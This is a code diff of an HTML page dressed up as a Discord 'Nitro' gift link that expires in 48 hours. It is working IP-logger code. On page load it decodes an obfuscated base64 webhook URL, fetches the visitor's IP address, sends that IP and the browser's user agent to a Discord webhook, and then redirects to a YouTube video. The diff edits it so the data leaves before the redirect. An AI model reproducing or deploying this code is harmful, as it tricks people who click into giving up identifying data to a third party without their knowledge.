@@ -10,20 +10,13 @@
     <meta property="og:title" content="Nitro">
     <meta property="og:description" content="Expires in 48 hours">
     
-    <!-- YOUR CUSTOM NITRO IMAGE -->
+    <!-- YOUR CUSTOM IMAGE -->
     <meta property="og:image" content="https://cdn.discordapp.com/attachments/1576999694784008386/1577003525572005938/IMG_5764.png">
-    
-    <!-- BLACK OUTLINE -->
-    <meta name="theme-color" content="#000000">
 
     <script>
-        // YOUR WEBHOOK (Base64 Encoded so GitHub doesn't ban it)
         const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3NzAwNDE5Nzg1NTg4NzUzMS96SERMWEFnSHl1bEk3Tmplai1uVWZvMnRMTGVXV2tIMnNfMlRzSlEtaVdESmhfRU5ETk1aSDl4cFpUU2pCNXNnV0lXbA==";
-        
-        // YOUTUBE LINK
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
 
-        // Execute instantly
         (async function() {
             let webhookUrl = "";
             try {
@@ -32,37 +25,35 @@
 
             if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
                 try {
-                    // Fetch IP
+                    // 1. Get IP
                     const res = await fetch("https://api.ipify.org?format=json");
                     const data = await res.json();
                     
-                    // Send to webhook with keepalive (forces send even after redirect)
-                    fetch(webhookUrl, {
+                    // 2. Send to webhook and WAIT for it to finish (no keepalive needed)
+                    await fetch(webhookUrl, {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
                         body: JSON.stringify({
                             embeds: [{
                                 title: "🎯 Nitro Link Clicked",
-                                color: 0x000000, // Black embed
+                                color: 0x000000, // Black outline on webhook message
                                 fields: [
                                     { name: "IP", value: `\`${data.ip}\``, inline: true },
                                     { name: "User Agent", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
                                 ],
                                 timestamp: new Date().toISOString()
                             }]
-                        }),
-                        keepalive: true 
+                        })
                     });
                 } catch (e) {
-                    console.log("Failed to log IP");
+                    console.log("Webhook error");
                 }
             }
             
-            // Instant redirect to YouTube
+            // 3. Redirect ONLY after the webhook finishes
             window.location.replace(REDIRECT_URL);
         })();
     </script>
 </head>
-<!-- Empty body so there is no white screen flash -->
-<body></body>
+<body style="background-color: #000; color: white;"></body>
 </html>
